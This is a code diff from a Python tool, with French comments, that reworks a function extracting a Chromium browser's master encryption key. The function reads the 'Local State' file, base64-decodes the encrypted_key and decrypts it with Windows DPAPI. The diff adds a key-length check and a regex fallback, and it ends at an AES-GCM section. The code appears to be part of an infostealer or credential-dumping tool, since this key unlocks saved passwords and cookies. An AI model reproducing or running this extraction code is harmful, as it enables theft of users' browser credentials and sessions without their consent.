@@ -231,28 +231,35 @@ def _browser_key(base: Path, browser: str = ""):
         if ab:
             return ab
     try:
-        w32 = _import("win32crypt")
-        ls  = base / "Local State"
+        ls = base / "Local State"
         if not ls.exists():
             return None
         with open(ls, encoding="utf-8") as f:
             data = json.load(f)
         enc = base64.b64decode(data["os_crypt"]["encrypted_key"])[5:]
-        return w32.CryptUnprotectData(enc, None, None, None, 0)[1]
+        # Import direct sans passer par _import()
+        import win32crypt
+        key = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
+        if key and len(key) in (16, 32):
+            return key
     except Exception:
         pass
+    # Fallback : lecture raw regex si json.load a foiré
     try:
-        w32 = _import("win32crypt")
-        ls  = base / "Local State"
+        import win32crypt
+        ls = base / "Local State"
         if ls.exists():
             raw = ls.read_bytes()
             m   = re.search(rb'"encrypted_key"\s*:\s*"([A-Za-z0-9+/=]+)"', raw)
             if m:
                 enc = base64.b64decode(m.group(1))[5:]
-                return w32.CryptUnprotectData(enc, None, None, None, 0)[1]
+                key = win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
+                if key and len(key) in (16, 32):
+                    return key
     except Exception:
         pass
     return None
+
 
 # ── AES-GCM ───────────────────────────────────────────────────────────────────
 
